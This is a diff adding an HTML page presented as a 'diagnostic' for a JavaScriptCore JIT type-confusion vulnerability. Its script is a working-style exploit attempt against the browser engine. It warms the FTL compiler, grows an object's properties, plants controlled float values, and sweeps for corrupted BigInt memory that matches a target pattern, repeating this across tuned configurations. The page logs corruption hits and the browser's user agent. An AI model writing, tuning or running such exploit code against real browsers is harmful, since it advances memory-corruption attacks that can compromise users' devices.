@@ -1,0 +1,241 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>CVE-2026-132519 Diagnostic</title>
+<style>
+body{background:#111;color:#0f0;font:11px/1.4 monospace;padding:8px;margin:0}
+#log{white-space:pre-wrap;word-break:break-all}
+h3{color:#ff0;margin:8px 0 4px}
+</style>
+</head>
+<body>
+<h3>CVE-2026-132519 — JSC Diagnostic</h3>
+<div>Probing FTL type confusion on this JSC build...</div>
+<div id="log"></div>
+<script>
+const L = document.getElementById('log');
+function log(s) { L.textContent += s + '\n'; }
+
+// Conversion helpers
+const cvt = new ArrayBuffer(8), cf = new Float64Array(cvt), cu = new BigUint64Array(cvt);
+function f2b(f) { cf[0] = f; return cu[0]; }
+function b2f(b) { cu[0] = b; return cf[0]; }
+function hx(n) { return '0x' + n.toString(16); }
+function id() { return this; }
+
+// Test configurations — vary TLC and GROW more aggressively
+const CONFIGS = [
+  // Original params
+  { tlc: 200000, grow: 350000, label: 'original' },
+  // Much lower TLC — maybe FTL kicks in earlier on 26.5.2
+  { tlc: 10000,  grow: 350000, label: 'low-tlc' },
+  { tlc: 50000,  grow: 350000, label: 'med-tlc' },
+  // Higher TLC
+  { tlc: 500000, grow: 350000, label: 'high-tlc' },
+  // Different GROW values
+  { tlc: 200000, grow: 100000, label: 'low-grow' },
+  { tlc: 200000, grow: 500000, label: 'high-grow' },
+  // Combos
+  { tlc: 50000,  grow: 100000, label: 'both-low' },
+  { tlc: 500000, grow: 500000, label: 'both-high' },
+  // Very low — baseline DFG only (no FTL)
+  { tlc: 1000,   grow: 50000,  label: 'dfg-only' },
+  // Extreme
+  { tlc: 1000000,grow: 350000, label: 'extreme-tlc' },
+];
+
+async function sleep(ms) { return new Promise(r => setTimeout(r, ms)); }
+
+async function tryConfig(cfg) {
+  const {tlc, grow, label} = cfg;
+  log('\n--- CONFIG: ' + label + ' (TLC=' + tlc + ' GROW=' + grow + ') ---');
+
+  try {
+    function wf(o, x, src) { for (let p in o) { const w = src[p]; if (w !== undefined) id.call(x)[p] = w; } }
+    function rf(o, x) { let r = 0; for (let p in o) r = id.call(x)[p]; return r; }
+
+    let x = { k: 1 };
+    const b0 = 2n ** 64n, b1 = 2n ** 64n, b2 = 2n ** 64n, b3 = 2n ** 64n;
+    const LENPAT = b2f(0x0000006400000064n);
+    const pad = { p0: 1.5, p1: LENPAT };
+    const anchorV = { a: null, z: LENPAT };
+    for (let i = 0; i < 6; i++) anchorV['q' + i] = i;
+    const x2 = { k: 7 };
+    const arrs = [];
+    for (let i = 0; i < 64; i++) { const a = [1.5, 1.5, 2.5, 3.5, 4.5, 5.5, 6.5, 7.5]; a[0] = 1.5; arrs.push(a); }
+    const PLANTVAL = b2f(0x0000ffffffffffffn);
+
+    function Base() { return x; }
+    for (let i = 0; i < 150; ++i) { class C extends Base { #m() { } } new C(); }
+    Object.defineProperty(x, 'k', { value: 1, writable: true, enumerable: true, configurable: false });
+
+    // JIT warmup phase
+    const t0 = Date.now();
+    wf({ k: 9 }, x, { k: 1 });
+    const empty = {};
+    for (let i = 0; i < tlc; ++i) {
+      wf(empty, x, empty);
+      rf({}, x);
+      if ((i & 1023) === 0) wf({ k: 9 }, x, { k: PLANTVAL });
+    }
+    const t1 = Date.now();
+    log('  JIT warmup: ' + (t1 - t0) + 'ms');
+
+    // Dwell time for OSR
+    const st = Date.now();
+    while (Date.now() - st < 600) { }
+    log('  OSR dwell: 600ms');
+
+    // Property explosion
+    const t2 = Date.now();
+    for (let i = 0; i < grow; ++i)
+      Object.defineProperty(x, 'p' + i, { value: 1000 + i, writable: true, enumerable: true, configurable: true });
+    const t3 = Date.now();
+    log('  Property grow: ' + (t3 - t2) + 'ms (' + grow + ' props)');
+
+    function protoHit(o) { return o.hasOwnProperty; }
+    for (let i = 0; i < 8; ++i) protoHit(x);
+
+    // Diagnostic: check BigInt values BEFORE sweep
+    const preB0 = (b0 >> 64n) & 0xffffffffffffffffn;
+    const preB1 = (b1 >> 64n) & 0xffffffffffffffffn;
+    const preB2 = (b2 >> 64n) & 0xffffffffffffffffn;
+    const preB3 = (b3 >> 64n) & 0xffffffffffffffffn;
+    log('  Pre-sweep BigInts:');
+    log('    b0=' + hx(preB0) + ' b1=' + hx(preB1));
+    log('    b2=' + hx(preB2) + ' b3=' + hx(preB3));
+
+    // Check if ANY bigint was corrupted (not just PATTERN match)
+    const pristine = 0x10000000000000000n; // 2^64 >> 64 should be 1
+    const anyCorrupt = (preB0 !== 1n || preB1 !== 1n || preB2 !== 1n || preB3 !== 1n);
+    if (anyCorrupt) {
+      log('  *** CORRUPTION DETECTED PRE-SWEEP ***');
+    }
+
+    // Extended sweep — wider range, every step
+    const PATTERN = 0xfffe000000000005n;
+    let hitS = -1, B = null;
+    let corruptS = -1, corruptVal = 0n;
+
+    for (let s = 1; s <= Math.min(grow - 1, 200); s++) {
+      wf(x, x, { ['p' + (s - 1)]: 5 });
+
+      const v0 = (b0 >> 64n) & 0xffffffffffffffffn;
+      const v1 = (b1 >> 64n) & 0xffffffffffffffffn;
+      const v2 = (b2 >> 64n) & 0xffffffffffffffffn;
+      const v3 = (b3 >> 64n) & 0xffffffffffffffffn;
+
+      // Check for PATTERN match
+      if (v0 === PATTERN) { hitS = s; B = b0; break; }
+      if (v1 === PATTERN) { hitS = s; B = b1; break; }
+      if (v2 === PATTERN) { hitS = s; B = b2; break; }
+      if (v3 === PATTERN) { hitS = s; B = b3; break; }
+
+      // Check for ANY corruption (value changed from pristine)
+      if (corruptS < 0) {
+        if (v0 !== 1n) { corruptS = s; corruptVal = v0; }
+        else if (v1 !== 1n) { corruptS = s; corruptVal = v1; }
+        else if (v2 !== 1n) { corruptS = s; corruptVal = v2; }
+        else if (v3 !== 1n) { corruptS = s; corruptVal = v3; }
+      }
+    }
+
+    if (hitS >= 0) {
+      log('  *** HIT at s=' + hitS + ' ***');
+      return true;
+    }
+
+    if (corruptS >= 0) {
+      log('  PARTIAL: corruption at s=' + corruptS + ' val=' + hx(corruptVal));
+      log('  (type confusion WORKS but encoding differs)');
+    } else {
+      log('  NO-HIT swept 1..200');
+    }
+
+    // Post-sweep BigInt state
+    const postB0 = (b0 >> 64n) & 0xffffffffffffffffn;
+    const postB1 = (b1 >> 64n) & 0xffffffffffffffffn;
+    log('  Post-sweep: b0=' + hx(postB0) + ' b1=' + hx(postB1));
+
+    // Check if the for-in wf call even modifies x's properties
+    log('  x.p0=' + x['p0'] + ' x.p4=' + x['p4'] + ' x.p10=' + x['p10']);
+
+    return false;
+  } catch (err) {
+    log('  EXC: ' + err.message);
+    return false;
+  }
+}
+
+// Also test: does BigInt even work correctly on this JSC?
+function testBigInt() {
+  log('\n=== BIGINT BASELINE ===');
+  try {
+    const v = 2n ** 64n;
+    log('  2^64 = ' + hx(v));
+    const shifted = (v >> 64n) & 0xffffffffffffffffn;
+    log('  (2^64 >> 64) & mask = ' + hx(shifted));
+    const test = 0xfffe000000000005n;
+    log('  PATTERN literal = ' + hx(test));
+    log('  BigInt OK');
+  } catch(e) {
+    log('  BigInt FAILED: ' + e.message);
+  }
+}
+
+// Test: does for-in with putByVal actually trigger FTL?
+function testForInFTL() {
+  log('\n=== FOR-IN FTL PROBE ===');
+  try {
+    let obj = { a: 1, b: 2, c: 3 };
+    function writer(o, dst, src) {
+      for (let p in o) {
+        const w = src[p];
+        if (w !== undefined) id.call(dst)[p] = w;
+      }
+    }
+    // Warm up heavily
+    const t0 = Date.now();
+    for (let i = 0; i < 500000; i++) {
+      writer(obj, obj, { a: i });
+    }
+    const t1 = Date.now();
+    log('  500K for-in iterations: ' + (t1 - t0) + 'ms');
+    log('  obj.a=' + obj.a);
+
+    // If FTL kicked in, iterations should be very fast
+    // DFG: ~200-500ms for 500K, FTL: <100ms
+    if ((t1 - t0) < 100) {
+      log('  -> Likely FTL compiled (very fast)');
+    } else if ((t1 - t0) < 300) {
+      log('  -> Likely DFG compiled');
+    } else {
+      log('  -> Possibly interpreter/baseline only');
+    }
+  } catch(e) {
+    log('  FTL probe error: ' + e.message);
+  }
+}
+
+async function run() {
+  log('UserAgent: ' + navigator.userAgent);
+  log('Date: ' + new Date().toISOString());
+
+  testBigInt();
+  testForInFTL();
+
+  await sleep(100);
+
+  for (const cfg of CONFIGS) {
+    await tryConfig(cfg);
+    await sleep(200); // let GC settle between runs
+  }
+
+  log('\n=== DONE ===');
+}
+
+run();
+</script>
+</body>
+</html>
